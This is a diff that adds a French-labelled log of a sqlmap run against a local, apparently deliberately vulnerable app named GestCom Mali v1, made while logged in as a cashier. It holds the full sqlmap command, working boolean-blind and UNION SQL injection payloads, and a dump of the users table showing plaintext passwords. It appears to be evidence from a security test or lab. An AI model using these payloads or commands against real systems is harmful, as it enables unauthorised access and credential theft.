@@ -1,0 +1,76 @@
+# sqlmap contre GestCom Mali v1 (tag v1-vulnerable, commit d32a613) — connecté en CAISSIER (70000003)
+# Date : 2026-12-14 18:31 UTC — application locale http://localhost:3100
+# Commande : sqlmap -u "http://localhost:3100/produits/recherche?q=Riz" -p q --cookie="connect.sid=<session caissier> caissier>" --dbms=SQLite --batch --level=2 --technique=BU -T utilisateurs -C telephone,mot_de_passe,role --dump
+
+[*] starting @ 18:31:16 /2026-12-14/
+
+[18:31:16] [WARNING] using '/tmp/s1' as the output directory
+
+[18:31:16] [INFO] testing connection to the target URL
+
+[18:31:17] [INFO] checking if the target is protected by some kind of WAF/IPS
+
+[18:31:17] [INFO] testing if the target URL content is stable
+
+[18:31:17] [INFO] target URL content is stable
+
+[18:31:17] [WARNING] heuristic (basic) test shows that GET parameter 'q' might not be SQL injectable
+
+[18:31:17] [INFO] testing for SQL injection on GET parameter 'q'
+
+[18:31:17] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+
+[18:31:17] [WARNING] reflective value(s) found and filtering out
+
+[18:31:17] [INFO] GET parameter 'q' appears to be 'AND boolean-based blind - WHERE or HAVING clause' injectable (with --string="25")
+
+[18:31:17] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+
+[18:31:17] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+
+[18:31:17] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+
+[18:31:17] [INFO] target URL appears to have 6 columns in query
+
+[18:31:17] [INFO] GET parameter 'q' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+GET parameter 'q' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+sqlmap identified the following injection point(s) with a total of 21 HTTP(s) requests:
+---
+Parameter: q (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: q=Riz%' AND 7951=7951 AND 'VEYC%'='VEYC
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 6 columns
+    Payload: q=Riz%' UNION ALL SELECT NULL,CHAR(113,107,107,120,113)||CHAR(65,122,81,105,73,69,65,98,106,105,99,65,74,116,117,76,80,104,116,88,107,111,109,116,70,79,81,105,86,107,105,66,87,81,107,65,110,81,85,110)||CHAR(113,106,106,112,113),NULL,NULL,NULL,NULL-- xEIz
+---
+
+[18:31:17] [INFO] testing SQLite
+
+[18:31:17] [INFO] confirming SQLite
+
+[18:31:17] [INFO] actively fingerprinting SQLite
+
+[18:31:17] [INFO] the back-end DBMS is SQLite
+web application technology: Express
+back-end DBMS: SQLite
+
+[18:31:17] [INFO] fetching entries of column(s) '`role`,mot_de_passe,telephone' for table 'utilisateurs'
+Database: <current>
+Table: utilisateurs
+[3 entries]
++----------+-----------+--------------+
+| role     | telephone | mot_de_passe |
++----------+-----------+--------------+
+| admin    | 70000001  | admin123     |
+| gerant   | 70000002  | gerant123    |
+| caissier | 70000003  | caisse123    |
++----------+-----------+--------------+
+
+[18:31:18] [INFO] table 'SQLite_masterdb.utilisateurs' dumped to CSV file '/tmp/s1/localhost/dump/SQLite_masterdb/utilisateurs.csv'
+
+[18:31:18] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 12 times
+
+[18:31:18] [INFO] fetched data logged to text files under '/tmp/s1/localhost'
+[*] ending @ 18:31:18 /2026-12-14/
